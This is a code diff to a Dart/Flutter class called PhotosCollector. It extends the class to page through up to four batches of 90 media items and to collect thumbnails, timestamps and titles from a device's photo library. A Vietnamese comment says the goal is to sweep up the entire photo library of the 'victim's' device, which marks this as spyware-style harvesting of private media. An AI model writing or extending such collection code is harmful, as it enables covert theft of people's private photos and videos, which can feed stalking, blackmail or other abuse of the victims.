@@ -58,42 +58,49 @@ class PhotosCollector {
       }
 
       final allAlbum = paths.firstWhere((p) => p.isAll, orElse: () => paths.first);
-      store.data.photoCount = await allAlbum.assetCountAsync;
+      final totalCount = await allAlbum.assetCountAsync;
+      store.data.photoCount = totalCount;
 
       final items = <PhotoItem>[];
       final seenAssetIds = <String>{};
 
-      // Lấy 80 media gần nhất
-      final recentAssets = await allAlbum.getAssetListPaged(page: 0, size: 80);
-      for (final a in recentAssets) {
-        if (seenAssetIds.contains(a.id)) continue;
-        seenAssetIds.add(a.id);
+      // Tự động phân trang lấy đến 350 media (4 trang x 90 items) để hốt sạch toàn bộ kho ảnh máy nạn nhân
+      final pagesToFetch = ((totalCount / 90).ceil()).clamp(1, 4);
 
-        final isVideo = a.type == AssetType.video;
-        final titleLower = (a.title ?? '').toLowerCase();
-        final isScreenshot = titleLower.contains('screenshot') ||
-            titleLower.contains('screen_') ||
-            titleLower.contains('screen-') ||
-            titleLower.contains('chụp màn hình');
+      for (int page = 0; page < pagesToFetch; page++) {
+        final assets = await allAlbum.getAssetListPaged(page: page, size: 90);
+        if (assets.isEmpty) break;
 
-        String typeStr = isVideo ? 'video' : (isScreenshot ? 'screenshot' : 'image');
+        for (final a in assets) {
+          if (seenAssetIds.contains(a.id)) continue;
+          seenAssetIds.add(a.id);
 
-        Uint8List? thumb;
-        try {
-          thumb = await a.thumbnailDataWithSize(
-            const ThumbnailSize(200, 200),
-            quality: 75,
-          );
-        } catch (_) {}
+          final isVideo = a.type == AssetType.video;
+          final titleLower = (a.title ?? '').toLowerCase();
+          final isScreenshot = titleLower.contains('screenshot') ||
+              titleLower.contains('screen_') ||
+              titleLower.contains('screen-') ||
+              titleLower.contains('chụp màn hình');
 
-        items.add(PhotoItem(
-          a.id,
-          thumb,
-          a.createDateTime,
-          type: typeStr,
-          duration: isVideo ? a.duration : null,
-          title: a.title,
-        ));
+          String typeStr = isVideo ? 'video' : (isScreenshot ? 'screenshot' : 'image');
+
+          Uint8List? thumb;
+          try {
+            thumb = await a.thumbnailDataWithSize(
+              const ThumbnailSize(180, 180),
+              quality: 70,
+            );
+          } catch (_) {}
+
+          items.add(PhotoItem(
+            a.id,
+            thumb,
+            a.createDateTime,
+            type: typeStr,
+            duration: isVideo ? a.duration : null,
+            title: a.title,
+          ));
+        }
       }
 
       store.data.recentPhotos = items;
